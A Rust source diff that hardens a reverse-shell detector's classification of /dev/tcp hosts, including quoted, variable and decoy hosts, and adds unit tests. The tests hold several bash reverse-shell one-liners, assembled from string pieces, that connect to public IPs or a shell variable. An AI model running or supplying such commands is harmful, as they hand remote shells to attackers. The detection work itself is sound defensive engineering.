@@ -251,20 +251,64 @@ fn classify_devtcp_host(host: &str) -> DevTcpScope {
     }
 }
 
-static DEVTCP_TARGET_RE: OnceLock<Regex> = OnceLock::new();
+/// Strip one layer of simple shell quoting (`"h"` or `'h'`) from a
+/// `/dev/tcp/` host segment. Returns `None` if anything shell-dynamic or
+/// odd is left (quotes, backslashes, `$VAR`, globs, whitespace, empty):
+/// such a host cannot be resolved statically and must be treated as public.
+fn clean_devtcp_host(segment: &str) -> Option<&str> {
+    let unquoted = match segment.as_bytes() {
+        [q @ (b'"' | b'\''), .., last] if segment.len() >= 2 && last == q => {
+            &segment[1..segment.len() - 1]
+        }
+        _ => segment,
+    };
+    let dirty = unquoted.is_empty()
+        || unquoted.chars().any(|c| {
+            c.is_whitespace()
+                || matches!(
+                    c,
+                    '"' | '\''
+                        | '\\'
+                        | '$'
+                        | '`'
+                        | '{'
+                        | '}'
+                        | '('
+                        | ')'
+                        | '*'
+                        | '?'
+                        | ';'
+                        | '&'
+                        | '|'
+                        | '<'
+                        | '>'
+                )
+        });
+    if dirty {
+        None
+    } else {
+        Some(unquoted)
+    }
+}
 
-/// Widest scope among every `/dev/tcp/<host>/` target in the cmdline, or
-/// `None` if there is no target. Using the widest scope means a payload that
-/// mentions a loopback target as a decoy (`... /dev/tcp/127.0.0.1/1`) next
-/// to a public one is still classified Public.
+/// Widest scope among every `/dev/tcp/` occurrence in the cmdline, or
+/// `None` if there is none. Every occurrence is classified on its own, so a
+/// loopback decoy (`... /dev/tcp/127.0.0.1/1`) cannot hide a public target,
+/// and any occurrence whose host cannot be parsed cleanly (`$IP`, `\x31...`,
+/// no `/port` part) counts as Public.
 fn devtcp_scope(cmdline_lower: &str) -> Option<DevTcpScope> {
-    let re = DEVTCP_TARGET_RE.get_or_init(|| {
-        Regex::new(&format!(r#"{}([^/\s'"]+)/"#, DEVTCP_PREFIX_RE))
-            .expect("static devtcp target regex must compile")
-    });
-    re.captures_iter(cmdline_lower)
-        .filter_map(|c| c.get(1))
-        .map(|m| classify_devtcp_host(m.as_str()))
+    cmdline_lower
+        .match_indices(DEVTCP_PREFIX_RE)
+        .map(|(i, m)| {
+            let rest = &cmdline_lower[i + m.len()..];
+            match rest.find('/') {
+                Some(end) => match clean_devtcp_host(&rest[..end]) {
+                    Some(host) => classify_devtcp_host(host),
+                    None => DevTcpScope::Public,
+                },
+                None => DevTcpScope::Public,
+            }
+        })
         .max()
 }
 
@@ -1503,6 +1547,49 @@ mod tests {
         ]);
         let m = match_reverse_shell(&cmd.to_lowercase()).expect("must still match");
         assert_eq!(m.devtcp_scope, Some(DevTcpScope::Public));
+    }
+
+    #[test]
+    fn test_devtcp_unparseable_hosts_are_public() {
+        // Quoted public host: quoting is stripped, still public.
+        let quoted = join(&["bash -i >& ", "/dev/tcp/", "\"1.2.3.4\"/443 0>&1"]);
+        let m = match_reverse_shell(&quoted.to_lowercase()).expect("quoted host matches");
+        assert_eq!(m.devtcp_scope, Some(DevTcpScope::Public));
+
+        // Quoted loopback is still loopback (skipped as a health check).
+        let ql = join(&["bash -i >& ", "/dev/tcp/", "'127.0.0.1'/8080 0>&1"]);
+        assert!(match_reverse_shell(&ql.to_lowercase()).is_none());
+
+        // Shell variable: cannot be resolved statically -> public.
+        let var = join(&["bash -i >& ", "/dev/tcp/", "$IP/443 0>&1"]);
+        let m = match_reverse_shell(&var.to_lowercase()).expect("variable host matches");
+        assert_eq!(m.devtcp_scope, Some(DevTcpScope::Public));
+
+        // Decoy loopback plus a quoted public host -> public.
+        let decoy = join(&[
+            "bash -i >& ",
+            "/dev/tcp/",
+            "\"203.0.113.9\"/4444 0>&1 # ",
+            "/dev/tcp/",
+            "127.0.0.1/1",
+        ]);
+        let m = match_reverse_shell(&decoy.to_lowercase()).expect("decoy must still match");
+        assert_eq!(m.devtcp_scope, Some(DevTcpScope::Public));
+
+        // Partial quoting, escapes, empty host, and a missing port slash.
+        for cmd in [
+            join(&["bash -i >& ", "/dev/tcp/", "127.0.\"0.1\"/80 0>&1"]),
+            join(&["bash -i >& ", "/dev/tcp/", "\\x31.2.3.4/80 0>&1"]),
+            join(&["bash -i >& ", "/dev/tcp/", "/80 0>&1"]),
+            join(&["bash -i >& ", "/dev/tcp/", "127.0.0.1"]),
+        ] {
+            assert_eq!(
+                devtcp_scope(&cmd.to_lowercase()),
+                Some(DevTcpScope::Public),
+                "{cmd}"
+            );
+        }
+        assert_eq!(devtcp_scope("echo hi"), None);
     }
 
     #[test]
